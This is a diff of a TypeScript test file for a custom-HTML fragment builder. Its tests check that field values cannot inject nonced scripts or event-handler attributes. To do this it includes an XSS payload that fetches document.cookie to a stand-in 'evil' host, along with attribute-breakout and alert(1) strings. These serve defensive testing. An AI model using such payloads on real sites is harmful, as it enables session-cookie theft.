@@ -1,38 +1,23 @@
-import { renderCustomHtml } from './customHtml';
+import { createCustomHtmlFragment } from './customHtml';
 import { fieldValues } from '../../../utils/init';
 import { setCspNonce } from '../../../utils/csp';
 
 const INJECTED = "<script>fetch('//evil?c='+document.cookie)</script>";
 
-function parse(html: string) {
-  const template = document.createElement('template');
-  template.innerHTML = html;
-  return template.content;
-}
-
-describe('renderCustomHtml', () => {
-  beforeEach(() => {
-    fieldValues.name = INJECTED;
-  });
+describe('createCustomHtmlFragment', () => {
+  beforeEach(() => setCspNonce('n1'));
   afterEach(() => {
     delete fieldValues.name;
     setCspNonce(undefined);
   });
 
-  it('substitutes values as before when no nonce is set', () => {
-    const html = renderCustomHtml('<p>Hello {{name}}</p>');
+  it("nonces the author's scripts and fills values in as text", () => {
+    fieldValues.name = INJECTED;
 
-    expect(html).toBe(`<p>Hello ${INJECTED}</p>`);
-  });
-
-  it("nonces the author's scripts but not a script from a field value", () => {
-    setCspNonce('n1');
-
-    const html = renderCustomHtml(
+    const fragment = createCustomHtmlFragment(
       '<p>Hello {{name}}</p><script>window.ok = 1</script><style>p{}</style>'
     );
 
-    const fragment = parse(html);
     const scripts = fragment.querySelectorAll('script');
     expect(scripts).toHaveLength(1);
     expect(scripts[0].getAttribute('nonce')).toBe('n1');
@@ -40,23 +25,58 @@ describe('renderCustomHtml', () => {
     expect(fragment.querySelector('p')?.textContent).toBe(`Hello ${INJECTED}`);
   });
 
-  it('leaves author scripts that use variables un-nonced', () => {
-    setCspNonce('n2');
+  it("doesn't let a match that spans tags move a value into a nonced script", () => {
+    fieldValues.name = 'alert(1)';
 
-    const html = renderCustomHtml('<script>var n = "{{name}}"</script>');
+    const fragment = createCustomHtmlFragment(
+      '<script>// see {{</script><b>}}</b>\n{{name}}'
+    );
 
-    const script = parse(html).querySelector('script');
-    expect(script?.hasAttribute('nonce')).toBe(false);
+    const scripts = fragment.querySelectorAll('script');
+    expect(scripts).toHaveLength(1);
+    expect(scripts[0].textContent).toBe('// see {{');
+    expect(fragment.querySelector('b')?.textContent).toBe('}}');
+    expect(fragment.textContent).toContain('\nalert(1)');
   });
 
-  it('escapes values substituted into attributes', () => {
-    setCspNonce('n3');
+  it("keeps an author's script intact when braces span it", () => {
+    const fragment = createCustomHtmlFragment(
+      '<p>Use {{ to open</p><script>window.x = "}}"</script>'
+    );
+
+    const script = fragment.querySelector('script');
+    expect(script?.textContent).toBe('window.x = "}}"');
+    expect(script?.getAttribute('nonce')).toBe('n1');
+  });
+
+  it('leaves unresolved variables as written, without double-escaping', () => {
+    const fragment = createCustomHtmlFragment('<p>{{ a && b }}</p>');
+
+    expect(fragment.querySelector('p')?.textContent).toBe('{{ a && b }}');
+  });
+
+  it('leaves author scripts that use variables un-nonced', () => {
+    fieldValues.name = 'x';
+
+    const fragment = createCustomHtmlFragment(
+      '<script>var n = "{{name}}"</script>'
+    );
+
+    expect(fragment.querySelector('script')?.hasAttribute('nonce')).toBe(false);
+  });
+
+  it("fills attribute values but can't add attributes", () => {
     fieldValues.name = '" onmouseover="alert(1)';
 
-    const html = renderCustomHtml('<a title="{{name}}">x</a>');
+    const fragment = createCustomHtmlFragment(
+      '<a title="{{name}}">x</a><div {{name}}>y</div>'
+    );
 
-    const link = parse(html).querySelector('a');
+    const link = fragment.querySelector('a');
     expect(link?.getAttribute('title')).toBe('" onmouseover="alert(1)');
     expect(link?.hasAttribute('onmouseover')).toBe(false);
+    const div = fragment.querySelector('div');
+    expect(div?.hasAttribute('onmouseover')).toBe(false);
+    expect(div?.hasAttribute('{{name}}')).toBe(true);
   });
 });
